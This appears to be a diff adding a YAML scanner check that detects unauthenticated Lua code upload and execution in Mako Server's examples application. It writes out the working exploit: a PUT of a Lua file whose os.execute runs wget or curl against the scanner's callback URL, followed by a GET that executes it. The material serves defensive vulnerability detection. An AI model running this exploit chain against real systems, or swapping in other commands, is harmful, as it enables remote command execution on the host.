@@ -1,0 +1,101 @@
+# Mako Server 2.5 — unauthenticated Lua code upload and execution through the examples application (no CVE)
+#
+# The "examples" application of Mako Server 2.5 (and possibly other versions) lets anyone save a Lua file with
+# PUT /examples/save.lsp?ex=<name> and run it with GET /examples/manage.lsp?execute=true&ex=<name>&type=lua. Lua's
+# os.execute then runs a shell command.
+#
+# Detection (QoD 97, needs the scanner's OOB server): PUT /examples/save.lsp?ex=noctis<rand> with the Lua body
+#   os.execute('wget -q -O /dev/null <oob url> || curl -s -o /dev/null <oob url>')
+# must answer 204 from "Server: MakoServer.net"; GET /examples/manage.lsp?execute=true&ex=noctis<rand>&type=lua then
+# makes the target fetch the callback URL, which is reported. The command fetches one URL and nothing else; the
+# saved example file stays on the server (as with the original check, which pings the scanner instead).
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_mako_web_server_mult_vuln.nasl (GPL-2.0-only). Improvement over the NVT:
+# an HTTP callback instead of an ICMP echo (no raw packet capture needed), random example name.
+uid: d587c0ec-6a45-4bd4-a011-ff51328d6014
+name: "Mako Server examples application unauthenticated Lua code execution"
+description: |
+  Detects the unauthenticated Lua code upload and execution in the examples application of Mako Server 2.5, which
+  saves a posted Lua file and runs it with os.execute.
+
+  The test saves a short Lua file that makes the server request the scanner's callback URL, runs it and reports the
+  vulnerability when the callback arrives. It needs the scanner's out-of-band server and does nothing otherwise. A
+  small example file with a random name remains on the server.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [mako-server, lua, code-execution, rce, intrusive, oob]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# References: OpenVAS/Greenbone NASL 2017/gb_mako_web_server_mult_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ex: "noctis" + rand_hex(4) }
+    store_as: q
+
+  - id: init-oob-sent
+    action: set_var
+    var_name: oob_sent
+    var_value: false
+
+  - id: init-put
+    action: set_var
+    var_name: put
+    var_value: {status: 0, headers: {}}
+
+  - id: save
+    action: http_request
+    method: PUT
+    port: "{{port}}"
+    path: "/examples/save.lsp?ex={{q.ex}}"
+    headers:
+      Content-Type: "text/plain"
+    body: "os.execute('wget -q -O /dev/null {{oob_url}} || curl -s -o /dev/null {{oob_url}}')"
+    condition: "oob_enabled"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: put
+
+  - id: gate
+    action: script
+    code: |
+      let s = if type_of(put.headers["server"]) == "string" { put.headers["server"] } else { "" };
+      #{ ok: put.status == 204 && stridx(s, "MakoServer.net") >= 0 }
+    store_as: g
+
+  - id: run
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/examples/manage.lsp?execute=true&ex={{q.ex}}&type=lua"
+    condition: "oob_enabled && g.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: run_resp
+
+  - id: oob-sent
+    action: set_var
+    var_name: oob_sent
+    var_value: true
+    condition: "oob_enabled && g.ok"
+
+  - id: oob-wait
+    action: wait_oob
+    oob_timeout_secs: 20
+    condition: "oob_enabled && oob_sent"
+    on_success:
+      finding:
+        title: "Mako Server examples application unauthenticated Lua code execution"
+        description: "The examples application of Mako Server accepted a Lua file without authentication, ran it on request, and the file's os.execute call made the server request the scanner's callback URL, so an attacker can run arbitrary commands on the host."
+        remediation: "Remove the examples application from production Mako Server installations, update Mako Server and never expose its management or example pages to untrusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "OOB HTTP callback received after PUT /examples/save.lsp and GET /examples/manage.lsp?execute=true of a Lua file calling os.execute"
+      stop: true
